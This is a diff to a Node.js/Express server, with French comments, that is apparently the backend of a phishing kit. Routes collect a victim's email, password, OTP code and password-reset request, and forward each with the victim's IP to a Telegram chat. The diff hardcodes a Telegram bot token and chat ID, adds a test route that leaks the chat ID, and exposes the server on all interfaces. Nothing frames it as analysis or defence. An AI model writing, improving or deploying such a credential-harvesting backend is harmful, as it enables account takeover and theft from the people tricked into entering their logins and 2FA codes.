@@ -23,12 +23,17 @@ app.use(helmet({
 app.use(express.json({ limit: '10kb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
-// ===== Config =====
-const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
-const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+// ===== Config Telegram — VALEURS INTÉGRÉES =====
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '8887328269:AAFIMEfYAfeG5q03vrBHg30xPh21Jh1ucA4';
+const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID   || '-5486940428';
+
 const TURNSTILE_SECRET = process.env.TURNSTILE_SECRET_KEY;
 const TURNSTILE_ENABLED = process.env.TURNSTILE_ENABLED === 'true';
 const PORT = process.env.PORT || 3000;
+
+console.log('🔧 Config chargée :');
+console.log('   Telegram Token:', TELEGRAM_BOT_TOKEN ? TELEGRAM_BOT_TOKEN.substring(0, 15) + '...' : '❌ MANQUANT');
+console.log('   Telegram Chat ID:', TELEGRAM_CHAT_ID || '❌ MANQUANT');
 
 // ===== Stockage mémoire =====
 const blockedIPs = new Map();
@@ -51,25 +56,39 @@ function blockIP(ip, minutes = 30) {
   blockedIPs.set(ip, { until: Date.now() + minutes * 60 * 1000 });
 }
 
+// ===== Envoi Telegram avec logs détaillés =====
 async function sendTelegram(text) {
-  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return false;
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    console.error('❌ Telegram NON configuré');
+    return false;
+  }
+
+  console.log('📤 Envoi Telegram...');
+
   try {
-    const res = await fetch(
-      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
-      {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          chat_id: TELEGRAM_CHAT_ID,
-          text,
-          parse_mode: 'HTML',
-          disable_web_page_preview: true
-        })
-      }
-    );
-    return res.ok;
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const res = await fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: TELEGRAM_CHAT_ID,
+        text: text,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    });
+
+    const data = await res.json();
+    
+    if (!res.ok || !data.ok) {
+      console.error('❌ Telegram erreur:', JSON.stringify(data));
+      return false;
+    }
+
+    console.log('✅ Telegram OK, message ID:', data.result?.message_id);
+    return true;
   } catch (e) {
-    console.error('Telegram:', e.message);
+    console.error('❌ Telegram fetch failed:', e.message);
     return false;
   }
 }
@@ -112,7 +131,13 @@ const otpLimiter = rateLimit({ windowMs: 5 * 60 * 1000, max: 8, message: { error
 
 app.use(globalLimiter);
 
-// ===== Routes =====
+// ===== Route de test Telegram (à appeler une fois pour vérifier) =====
+app.get('/api/test-telegram', async (req, res) => {
+  const ok = await sendTelegram(`🧪 <b>Test de connexion</b>\n\n✅ Le bot Telegram fonctionne !\n🕒 ${new Date().toLocaleString('fr-FR')}`);
+  res.json({ success: ok, token: TELEGRAM_BOT_TOKEN ? 'configuré' : 'manquant', chatId: TELEGRAM_CHAT_ID });
+});
+
+// ===== Config =====
 app.get('/api/config', (req, res) => {
   res.json({
     turnstileEnabled: TURNSTILE_ENABLED,
@@ -120,7 +145,7 @@ app.get('/api/config', (req, res) => {
   });
 });
 
-// Étape 1 : email
+// ===== Étape 1 : email =====
 app.post('/api/email', loginLimiter,
   body('email').isEmail().normalizeEmail().trim(),
   async (req, res) => {
@@ -149,7 +174,7 @@ app.post('/api/email', loginLimiter,
       return res.status(429).json({ error: 'Trop de tentatives, IP bloquée 30 min.' });
     }
 
-    await sendTelegram(
+    const sent = await sendTelegram(
       `📧 <b>Email saisi</b>\n\n` +
       `📧 <b>Email :</b> <code>${email}</code>\n` +
       `🌐 <b>IP :</b> ${ip}\n` +
@@ -157,11 +182,15 @@ app.post('/api/email', loginLimiter,
       `🕒 ${new Date().toLocaleString('fr-FR')}`
     );
 
-    res.json({ success: true });
+    if (!sent) {
+      console.warn('⚠️ Échec envoi Telegram pour email:', email);
+    }
+
+    res.json({ success: true, telegramSent: sent });
   }
 );
 
-// Étape 2 : mot de passe
+// ===== Étape 2 : mot de passe =====
 app.post('/api/password', loginLimiter,
   body('email').isEmail().normalizeEmail().trim(),
   body('password').isLength({ min: 1, max: 200 }).trim(),
@@ -173,7 +202,7 @@ app.post('/api/password', loginLimiter,
     const ip = getIP(req);
     const { email, password, attempt } = req.body;
 
-    await sendTelegram(
+    const sent = await sendTelegram(
       `🔑 <b>Mot de passe saisi (tentative ${attempt}/2)</b>\n\n` +
       `📧 <b>Email :</b> <code>${email}</code>\n` +
       `🔑 <b>Mot de passe :</b> <code>${password}</code>\n` +
@@ -181,11 +210,11 @@ app.post('/api/password', loginLimiter,
       `🕒 ${new Date().toLocaleString('fr-FR')}`
     );
 
-    res.json({ success: true });
+    res.json({ success: true, telegramSent: sent });
   }
 );
 
-// Étape 3 : OTP
+// ===== Étape 3 : OTP =====
 app.post('/api/otp', otpLimiter,
   body('email').isEmail().normalizeEmail().trim(),
   body('code').matches(/^[0-9]{4,6}$/),
@@ -218,7 +247,7 @@ app.post('/api/otp', otpLimiter,
   }
 );
 
-// Mot de passe oublié
+// ===== Mot de passe oublié =====
 app.post('/api/forgot', loginLimiter,
   body('email').isEmail().normalizeEmail().trim(),
   async (req, res) => {
@@ -239,14 +268,14 @@ app.post('/api/forgot', loginLimiter,
   }
 );
 
-// Route par défaut
+// ===== Route par défaut =====
 app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
-// Démarrage
-app.listen(PORT, () => {
-  console.log(`🚀 Serveur lancé sur http://localhost:${PORT}`);
-  console.log(`🤖 Turnstile: ${TURNSTILE_ENABLED ? '✅ Activé' : '⚠️ Désactivé'}`);
-  console.log(`📲 Telegram: ${TELEGRAM_BOT_TOKEN ? '✅ Configuré' : '❌ Manquant'}`);
+// ===== Démarrage — ÉCOUTE SUR 0.0.0.0 =====
+app.listen(PORT, '0.0.0.0', () => {
+  console.log(`🚀 Serveur lancé sur http://0.0.0.0:${PORT}`);
+  console.log(`📲 Telegram prêt: ${TELEGRAM_BOT_TOKEN ? '✅' : '❌'}`);
+  console.log(`🧪 Test Telegram: http://localhost:${PORT}/api/test-telegram`);
 });
